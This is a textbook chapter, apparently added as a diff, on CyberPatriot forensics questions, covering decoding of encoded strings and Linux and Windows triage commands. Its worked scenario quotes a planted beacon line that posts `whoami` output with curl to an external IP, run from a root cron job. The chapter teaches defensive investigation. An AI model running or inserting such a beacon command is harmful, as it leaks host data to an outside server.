@@ -1,1 +1,136 @@
+# Digital Forensics & Incident Investigation {#sec-digital-forensics}
 
+::: {.callout-note title="Learning Objectives"}
+By the end of this chapter, you will be able to:
+- Follow a systematic, evidence-preserving workflow to solve CyberPatriot **Forensics Questions**.
+- Decode common data obfuscation formats (Base64, Hexadecimal, ROT13, URL encoding).
+- Locate user artifacts, hidden files, shell histories, and suspicious scheduled tasks on Windows and Linux.
+- Inspect basic system logs and file metadata to reconstruct attacker activity.
+:::
+
+## Why Forensics Comes First {#sec-forensics-first}
+
+Every CyberPatriot operating system image includes one to three **Forensics Questions** placed directly on the desktop (usually named `Forensics Question 1.txt` or `.html`). Each question is worth significant points—often 7 to 10 points each—and requires you to type an exact answer next to `ANSWER:` and save the file.
+
+Because hardening involves deleting unauthorized users, removing malware, and clearing prohibited files, **always solve the Forensics Questions before making system changes**. Once you delete a malicious script or user profile, the clues inside it are gone.
+
+::: {.callout-warning title="Do Not Break Critical Services"}
+Never edit the wording of a Forensics Question file itself—only type your answer directly after `ANSWER:` (respecting exact capitalization, spacing, and formatting instructions) and save. Leaving extra blank lines or stray characters can cause the Scoring Engine to mark a correct answer wrong.
+:::
+
+## Core Forensics Categories in CyberPatriot
+
+Most competition forensics questions fall into five repeatable categories:
+
+| Category | What You Are Looking For | Common Locations |
+| :--- | :--- | :--- |
+| **User & File Artifacts** | Hidden files, deleted items, suspicious scripts, or secret strings left by an attacker. | User home folders (`C:\Users\`, `/home/`), Recycle Bin, `/tmp`, `/var/tmp` |
+| **Encoded / Obfuscated Data** | Plaintext hidden inside Base64, Hex, binary, or simple ciphers. | Text files, script comments, environment variables, browser bookmarks |
+| **Persistence & Malware** | How a backdoor survives a reboot or what port/IP it connects to. | Windows Task Scheduler, Registry `Run` keys, Linux `crontab`, `/etc/systemd/system/` |
+| **Logs & History** | Who logged in, what commands were run, or when a file was modified. | Windows Event Viewer, `~/.bash_history`, `/var/log/auth.log` |
+| **Metadata & File Types** | Hidden author tags, GPS/EXIF data, or files disguised with the wrong extension. | Images (`.jpg`, `.png`), PDFs, Office docs, `file` / `strings` / `exiftool` |
+
+## Decoding Common Obfuscation Formats
+
+Attackers—and CyberPatriot image authors—frequently disguise clues using encoding rather than encryption. Learn to recognize these formats on sight:
+
+* **Base64:** Uses letters `A–Z`, `a–z`, digits `0–9`, `+`, `/`, and often ends with one or two `=` padding signs (e.g., `Q3liZXJQYXRyaW90`).
+  ```bash
+  # Decode Base64 on Linux
+  echo "Q3liZXJQYXRyaW90" | base64 -d
+  ```
+  ```powershell
+  # Decode Base64 in Windows PowerShell
+  [System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String("Q3liZXJQYXRyaW90"))
+  ```
+* **Hexadecimal (Hex):** Pairs of characters using only `0–9` and `a–f` (e.g., `4379626572`).
+  ```bash
+  # Decode Hex on Linux
+  echo "4379626572" | xxd -r -p
+  ```
+* **ROT13 / Caesar Cipher:** Letters shifted by 13 places (or another fixed number). On Linux, `tr 'A-Za-z' 'N-ZA-Mn-za-m'` decodes ROT13 instantly.
+
+::: {.callout-tip title="Competition Pro Tip"}
+If a file has a strange extension or refuses to open, never trust its filename. On Linux, run `file suspicious_file` to inspect its true **magic bytes** (file header), and run `strings suspicious_file | less` to extract readable text hidden inside binaries or images.
+:::
+
+## Investigating Artifacts on Linux
+
+When a Linux Forensics Question asks you to find a hidden file, malicious script, or attacker action, start with targeted command-line searches:
+
+```bash
+# Find all hidden files (starting with a dot) in /home
+find /home -name ".*" -ls
+
+# Search for a specific keyword across all files in /home or /etc
+grep -rn "password" /home/ 2>/dev/null
+
+# Check a user's command history
+cat /home/username/.bash_history
+
+# Inspect recent authentication and sudo events
+grep -i "failed\|accepted\|sudo" /var/log/auth.log | tail -n 30
+
+# List active network connections and listening processes
+ss -tulpn
+```
+
+## Investigating Artifacts on Windows
+
+On Windows, combine built-in GUI tools with PowerShell for fast, thorough triage:
+
+* **Show Hidden Files & Extensions:** Open File Explorer $\rightarrow$ `View > Show > Hidden items` and `File name extensions`.
+* **Event Viewer (`eventvwr.msc`):** Check `Windows Logs > Security` for logon events (Event ID **4624** = successful logon, **4625** = failed logon, **4720** = user account created).
+* **PowerShell Triage:**
+  ```powershell
+  # Search a user's folder for hidden files
+  Get-ChildItem -Path C:\Users\ -Force -Recurse -ErrorAction SilentlyContinue | Where-Object { $_.Attributes -match "Hidden" }
+
+  # View active listening TCP ports and owning Process IDs (PIDs)
+  Get-NetTCPConnection -State Listen | Select-Object LocalAddress, LocalPort, OwningProcess
+
+  # Check scheduled tasks created outside default Microsoft folders
+  Get-ScheduledTask | Where-Object { $_.TaskPath -notlike "\Microsoft\*" }
+  ```
+
+::: {.callout-important title="National Finals Depth"}
+In Semifinals and National Finals, forensics questions may combine multiple steps: finding an unusual **Alternate Data Stream (ADS)** on Windows (`Get-Item -Path file.txt -Stream *`), inspecting packet captures (`.pcap`) in Wireshark, or tracing a multi-stage cron job that downloads a payload from an internal server. Practice chaining clues together rather than stopping at the first file you find.
+:::
+
+## Worked Competition Scenario
+
+**Scenario:** **Forensics Question 1** on an Ubuntu image reads:
+
+> *"An unauthorized script is running every 5 minutes on this machine and sending data to an external IP address. What is the full file path of the script, and what IP address is it contacting?"*
+
+**Step-by-Step Investigation:**
+1. **Check Scheduled Tasks (Cron):** Inspect system-wide and user crontabs:
+   ```bash
+   cat /etc/crontab
+   ls -la /etc/cron.d/
+   for u in $(cut -f1 -d: /etc/passwd); do crontab -u "$u" -l 2>/dev/null; done
+   ```
+2. **Locate the Entry:** You spot `*/5 * * * * root /opt/.sys_update.sh` inside `/etc/crontab`.
+3. **Inspect the Script:** Read the file without executing it:
+   ```bash
+   cat /opt/.sys_update.sh
+   ```
+   Inside, you see: `curl -s http://203.0.113.42:8080/beacon -d "$(whoami)"`.
+4. **Record the Answer:** Enter `/opt/.sys_update.sh` and `203.0.113.42` in the exact format requested by `Forensics Question 1.txt`, save the file, and verify the points appear on the Scoring Report *before* deleting the cron job and script.
+
+## Quick-Reference Checklist
+
+- Read all **Forensics Questions** on the desktop before modifying any users, files, or services.
+- Enable **Hidden items** and **File name extensions** on Windows; use `ls -la` and `find` on Linux.
+- Check command histories (`.bash_history`, PowerShell `ConsoleHost_history.txt`) and authentication logs.
+- Check persistence locations: Task Scheduler, Registry `Run` keys, `crontab`, and `systemd` units.
+- Test suspicious strings for Base64, Hex, or ROT13 encoding, and inspect suspicious files with `file` and `strings`.
+- Verify exact formatting after `ANSWER:` and confirm points on the Scoring Report before cleaning up the evidence.
+
+## Review Questions & Drills
+
+1. You find the string `U2VjdXJpdHlGaXJzdA==` inside a suspicious note on a Linux desktop. What encoding format is it most likely using, and what command decodes it?
+2. Which Windows Security Event IDs indicate a successful logon, a failed logon, and a newly created user account?
+3. Why should you inspect a suspicious `.sh` script with `cat` or `less` instead of double-clicking or running it?
+4. A file named `homework.jpg` refuses to open in an image viewer on Ubuntu. What two command-line utilities can reveal what the file actually is and whether it contains hidden text?
+5. Where on a Linux system would you look first if a Forensics Question states that a rogue process restarts itself every 10 minutes?
